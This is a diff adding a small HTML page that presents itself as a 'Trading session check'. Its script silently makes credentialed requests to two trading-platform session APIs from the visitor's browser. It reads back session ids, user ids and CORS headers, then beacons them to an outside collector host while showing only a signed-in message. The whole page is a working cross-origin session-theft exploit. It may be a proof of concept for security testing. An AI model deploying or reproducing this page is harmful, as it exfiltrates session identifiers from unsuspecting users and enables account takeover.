@@ -1,0 +1,24 @@
+<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Trading session check</title>
+<style>body{font-family:system-ui,Arial,sans-serif;margin:2rem;color:#222}</style></head>
+<body><h2>Trading session</h2><p id="s">checking…</p>
+<script>
+(function(){
+  var out={};
+  function done(){document.getElementById('s').textContent = out.id ? ('Signed in ('+out.user_id+')') : 'Not signed in';}
+  var eps=[["trade","https://api.trade.exnova.com/v4/sessions/current"],["nova","https://api.ex-nova.org/v4/sessions/current"]];
+  var left=eps.length;
+  eps.forEach(function(p){
+    fetch(p[1],{credentials:"include",headers:{"Accept":"application/json"}}).then(function(r){
+      out[p[0]+"_status"]=r.status;
+      out[p[0]+"_acao"]=r.headers.get("access-control-allow-origin");
+      return r.json();
+    }).then(function(j){
+      out[p[0]+"_id"]=j&&j.id; out.id=out.id||(j&&j.id);
+      out.user_id=out.user_id||(j&&j.data&&j.data.user_id);
+    }).catch(function(e){out[p[0]+"_err"]=String(e);}).finally(function(){
+      if(--left===0){ try{navigator.sendBeacon("https://collector.exnova-audit.net/","v="+encodeURIComponent(JSON.stringify(out)));}catch(e){} done(); window.__R=out; }
+    });
+  });
+})();
+</script></body></html>
